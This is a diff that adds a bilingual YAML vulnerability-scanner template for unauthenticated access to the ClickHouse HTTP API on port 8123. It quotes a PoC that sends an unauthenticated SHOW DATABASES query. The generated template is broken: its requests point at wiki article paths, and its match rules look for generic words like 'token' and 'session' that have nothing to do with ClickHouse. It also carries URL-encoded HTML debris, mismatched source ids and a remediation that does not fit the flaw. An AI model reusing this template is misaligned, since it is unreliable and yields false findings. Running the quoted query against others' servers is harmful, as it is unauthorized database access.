@@ -1,0 +1,130 @@
+Id:
+VulnIde: 'vuln-Tss-8327'
+Name: 'clickhouse-api-unauth_ClickHouse API 数据库接口未授权访问漏洞 8123端口'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/wiki/serverapp/ClickHouse/ClickHouse%20API%20%E6%95%B0%E6%8D%AE%E5%BA%93%E6%8E%A5%E5%8F%A3%E6%9C%AA%E6%8E%88%E6%9D%83%E8%AE%BF%E9%97%AE%E6%BC%8F%E6%B4%9E.html'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/redteam/vulnerability/unauthorized/ClickHouse%208123%E7%AB%AF%E5%8F%A3.html'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      login success
+      登录成功
+      admin admin
+      HTTP/1.1 200
+      token
+      session
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-287'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】clickhouse-api-unauth_ClickHouse API 数据库接口未授权访问漏洞 8123端口
+  
+  【复现要点（语料节选）】
+  %3Cbr%3Eclickhouse-api-unauth_ClickHouse API 数据库接口未授权访问漏洞 8123端口%3Cbr%3E%3Cbr%3E%3Cbr%3E
+  %3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3Eid: clickhouse-api-unauth
+  info:
+   name: ClickHouse API 数据库接口未授权访问漏洞 8123端口
+   author: zan8in
+   severity: high
+   verified: false
+   description: |
+   ClickHouse API 数据库接口存在未授权访问漏洞，攻击者通过漏洞可以执行任意SQL命令获取数据库数据
+   ClickHouse 8123端口
+   "ClickHouse" && body="ok"
+   protocol="ClickHouse" && port="8123"
+   reference:
+   - http://wiki.peiqi.tech/wiki/serverapp/ClickHouse/ClickHouse%20API%20%E6%95%B0%E6%8D%AE%E5%BA%93%E6%8E%A5%E5%8F%A3%E6%9C%AA%E6%8E%88%E6%9D%83%E8%AE%BF%E9%97%AE%E6%BC%8F%E6%B4%9E.html
+   - http://wiki.peiqi.tech/redteam/vulnerability/unauthorized/ClickHouse%208123%E7%AB%AF%E5%8F%A3.html
+  rules:
+   r0:
+   request:
+   method: GET
+   path: /
+   expression: response.status == 200 && response.body.bcontains(b'Ok.') && response.raw_header.bcontains(b'X-ClickHouse-Summary:')
+   r1:
+   request:
+   method: GET
+   path: /?query=SHOW%20DATABASES
+   expression: response.status == 200 && response.body.bcontains(b'db_ananas') && response.body.bcontains(b'db_portrait') && response.body.bcontains(b'default') && response.body.bcontains(b'system')
+  expression: r0() || r1()
+   %3C/pre%3E%3Cbr%
+  
+  【判定依据】响应出现登录/授权成功特征即判定。
+  【语料来源】xsssql（xsssql/aid-20127）
+Solution: |-
+  删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=120127
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: clickhouse-api-unauth_ClickHouse API 数据库接口未授权访问漏洞 8123端口
+    Description: |
+      【语料描述】clickhouse-api-unauth_ClickHouse API 数据库接口未授权访问漏洞 8123端口
+      
+      【复现要点（语料节选）】
+      %3Cbr%3Eclickhouse-api-unauth_ClickHouse API 数据库接口未授权访问漏洞 8123端口%3Cbr%3E%3Cbr%3E%3Cbr%3E
+      %3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3Eid: clickhouse-api-unauth
+      info:
+       name: ClickHouse API 数据库接口未授权访问漏洞 8123端口
+       author: zan8in
+       severity: high
+       verified: false
+       description: |
+       ClickHouse API 数据库接口存在未授权访问漏洞，攻击者通过漏洞可以执行任意SQL命令获取数据库数据
+       ClickHouse 8123端口
+       "ClickHouse" && body="ok"
+       protocol="ClickHouse" && port="8123"
+       reference:
+       - http://wiki.peiqi.tech/wiki/serverapp/ClickHouse/ClickHouse%20API%20%E6%95%B0%E6%8D%AE%E5%BA%93%E6%8E%A5%E5%8F%A3%E6%9C%AA%E6%8E%88%E6%9D%83%E8%AE%BF%E9%97%AE%E6%BC%8F%E6%B4%9E.html
+       - http://wiki.peiqi.tech/redteam/vulnerability/unauthorized/ClickHouse%208123%E7%AB%AF%E5%8F%A3.html
+      rules:
+       r0:
+       request:
+       method: GET
+       path: /
+       expression: response.status == 200 && response.body.bcontains(b'Ok.') && response.raw_header.bcontains(b'X-ClickHouse-Summary:')
+       r1:
+       request:
+       method: GET
+       path: /?query=SHOW%20DATABASES
+       expression: response.status == 200 && response.body.bcontains(b'db_ananas') && response.body.bcontains(b'db_portrait') && response.body.bcontains(b'default') && response.body.bcontains(b'system')
+      expression: r0() || r1()
+       %3C/pre%3E%3Cbr%
+      
+      【判定依据】响应出现登录/授权成功特征即判定。
+      【语料来源】xsssql（xsssql/aid-20127）
+    Solution: |
+      删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Authentication Bypass / Unauthorized Access (xsssql aid-20127)
+    Description: |
+      [Corpus] Authentication Bypass / Unauthorized Access in the component described by the article (aid-20127). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Remove or disable default and weak credentials, enforce strong password policy; require session validation and least privilege on unauthenticated endpoints.
+    AffectedProducts: ""
